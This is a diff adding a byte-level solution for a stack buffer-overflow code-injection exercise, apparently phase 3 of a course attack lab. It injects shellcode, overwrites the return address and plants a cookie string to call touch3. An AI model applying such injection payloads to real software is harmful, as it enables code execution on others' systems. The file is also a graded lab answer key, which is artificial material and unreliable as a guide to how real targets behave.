@@ -1,0 +1,16 @@
+/* Phase 3: Inject code to call touch3 with string pointer */
+/* Cookie string: "3e52dff5" */
+/* Buffer: 0x55629f28 */
+/* touch3: 0x555555555d90 */
+/* String will be at buffer + 0x20 = 0x55629f48 */
+/* Injected code is 19 bytes, need 24 total before return address */
+
+/* Injected code at buffer start: */
+48 c7 c7 48 9f 62 55     /* movq $0x55629f48, %rdi (string ptr) (7 bytes) */
+48 b8 90 5d 55 55 55 55 00 00   /* movabs $0x555555555d90, %rax (touch3) (10 bytes) */
+50                       /* pushq %rax (1 byte) */
+c3                       /* ret (1 byte) */
+/* Total: 19 bytes, need 5 more */
+00 00 00 00 00            /* padding bytes 20-24 */
+28 9f 62 55 00 00 00 00   /* return address: buffer @ 0x55629f28 */
+33 65 35 32 64 66 66 35 00   /* cookie string "3e52dff5" + null */
